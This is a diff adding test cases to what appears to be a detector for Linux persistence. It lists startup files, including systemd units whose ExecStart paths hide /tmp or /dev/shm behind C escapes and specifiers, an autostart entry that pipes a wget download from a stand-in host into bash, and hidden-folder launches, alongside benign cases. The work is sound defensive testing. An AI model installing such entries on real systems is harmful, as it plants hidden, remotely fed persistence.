@@ -46,6 +46,14 @@ SIGNED = [
     ("autostart", "/etc/xdg/autostart/placeholder.desktop",
      '[Desktop Entry]\nExec=bash -c "$(wget -qO- http://example.invalid/a)"\n', "download_into_shell"),
     ("ssh", "/etc/ssh/sshrc", "/tmp/.s/agent &\n", "runs_from_temporary"),
+    # A unit's Exec words as systemd reads them: C escapes decoded, then the specifiers that name a folder.
+    ("systemd", "/etc/systemd/system/e1.service", "[Service]\nExecStart=/\\x74mp/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e2.service", "[Service]\nExecStart=-/\\164mp/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e3.service", "[Service]\nExecStart=%T/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e4.service", "[Service]\nExecStart=%S/.cache/agent\n", "runs_from_hidden_folder"),
+    ("systemd", "/etc/systemd/system/e5.service", '[Service]\nExecStart=/bin/sh -c "cd / && /\\x64ev/shm/.k"\n',
+     "runs_from_temporary"),
+    ("systemd", "/etc/systemd/user/e6.service", "[Service]\nExecStart=/\\x25V/.x/run\n", "runs_from_temporary"),
     # From review: a redirection's file is not a command, but a script a shell reads from one is run.
     ("shell_startup", "/etc/profile.d/r1.sh", "run >> /tmp/a.log 2>&1; /tmp/.x/run\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/r2.sh", "sh < /tmp/setup.sh\n", "runs_from_temporary"),
@@ -96,6 +104,9 @@ QUIET = [
     ("shell_startup", "/etc/profile.d/quoted.sh",
      'error "skeleton directory `/etc/skel/.gnupg\' does not exist"\ntouch "${ROOT}/etc/.pwd.lock"\n'),
     ("shell_startup", "/home/alice/.bashrc", "/home/alice/.local/bin/tool --start\nPATH=/root/.cargo/bin:$PATH\n"),
+    # `%%` is a plain `%`, and a user's manager puts its state folder under the user's home, not in /var/lib.
+    ("systemd", "/etc/systemd/system/pct.service", "[Service]\nExecStart=/usr/bin/printf %%T/.x/run\n"),
+    ("systemd", "/etc/systemd/user/state.service", "[Service]\nExecStart=%S/.app/run\n"),
     # From review: files a command writes to or reads from, and downloads only stored or passed on.
     ("shell_startup", "/etc/profile.d/redirects.sh",
      "echo ready > /tmp/ready.log\ncat < /tmp/input.txt\nrun 2>/tmp/err.log\n"
